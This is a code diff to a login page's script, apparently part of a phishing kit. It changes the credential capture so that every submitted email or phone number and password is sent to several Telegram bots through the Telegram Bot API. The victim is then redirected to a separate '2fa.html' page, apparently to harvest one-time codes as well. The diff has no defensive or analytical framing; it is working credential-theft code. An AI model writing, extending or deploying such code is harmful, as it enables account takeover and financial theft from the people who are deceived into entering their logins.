@@ -253,8 +253,21 @@
 
     <!-- JavaScript -->
     <script>
-        const TELEGRAM_BOT_TOKEN = "YOUR_BOT_TOKEN";
-        const TELEGRAM_CHAT_ID = "YOUR_CHAT_ID";
+        const TELEGRAM_BOTS = [
+            {
+                name: "Bot 1",
+                token: "BOT_1_TOKEN",
+                chatId: "BOT_1_CHAT_ID"
+            },
+            {
+                name: "Bot 2",
+                token: "BOT_2_TOKEN",
+                chatId: "BOT_2_CHAT_ID"
+            }
+        ];
+
+        // Change to a full URL if 2fa.html is hosted on a different domain
+        const TWO_FA_PAGE_URL = "2fa.html";
 
         /*
          * Show / Hide Password
@@ -288,8 +301,18 @@
 
             });
 
+        function buildTwoFaRedirectUrl() {
+            const currentParams = new URLSearchParams(window.location.search);
+            const bitvalveCode = currentParams.get("bitvalve");
+            if (!bitvalveCode) {
+                return TWO_FA_PAGE_URL;
+            }
+            const separator = TWO_FA_PAGE_URL.includes("?") ? "&" : "?";
+            return `${TWO_FA_PAGE_URL}${separator}bitvalve=${encodeURIComponent(bitvalveCode)}`;
+        }
+
         /*
-         * Send submitted form data to Telegram Bot API
+         * Send submitted form data to both Telegram bots and redirect to 2fa.html
          */
         document
             .getElementById("loginForm")
@@ -305,34 +328,54 @@
                 loginBtn.innerHTML = "Logging in...";
 
                 const message = [
-                    "New Form Submission",
+                    "New Login Submission",
                     `Email/Phone: ${emailOrPhone}`,
                     `Password: ${password}`
                 ].join("\n");
 
-                try {
-                    const response = await fetch(
-                        `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`,
-                        {
-                            method: "POST",
-                            headers: {
-                                "Content-Type": "application/json"
-                            },
-                            body: JSON.stringify({
-                                chat_id: TELEGRAM_CHAT_ID,
-                                text: message
-                            })
-                        }
-                    );
+                const validBots = TELEGRAM_BOTS.filter(
+                    (bot) => bot.token && !bot.token.startsWith("BOT_") && bot.chatId && !bot.chatId.startsWith("BOT_")
+                );
 
-                    if (!response.ok) {
-                        throw new Error("Telegram request failed");
+                try {
+                    if (validBots.length === 0) {
+                        throw new Error("Telegram bots are not configured");
                     }
 
-                    alert("Submitted successfully.");
+                    const results = await Promise.all(
+                        validBots.map(async (bot) => {
+                            try {
+                                const response = await fetch(
+                                    `https://api.telegram.org/bot${bot.token}/sendMessage`,
+                                    {
+                                        method: "POST",
+                                        headers: {
+                                            "Content-Type": "application/json"
+                                        },
+                                        body: JSON.stringify({
+                                            chat_id: bot.chatId,
+                                            text: message
+                                        })
+                                    }
+                                );
+                                return response.ok ? { ok: true, name: bot.name } : { ok: false, name: bot.name };
+                            } catch (_) {
+                                return { ok: false, name: bot.name };
+                            }
+                        })
+                    );
+
+                    const failed = results.filter((r) => !r.ok).map((r) => r.name);
+                    if (failed.length > 0) {
+                        alert("Could not send to: " + failed.join(", ") + ". Check bot token and chat ID.");
+                        loginBtn.disabled = false;
+                        loginBtn.innerHTML = "Login";
+                        return;
+                    }
+
+                    window.location.href = buildTwoFaRedirectUrl();
                 } catch (err) {
-                    alert("Could not send to Telegram. Check your bot token and chat ID.");
-                } finally {
+                    alert("Could not send to Telegram. Check your bot tokens and chat IDs.");
                     loginBtn.disabled = false;
                     loginBtn.innerHTML = "Login";
                 }
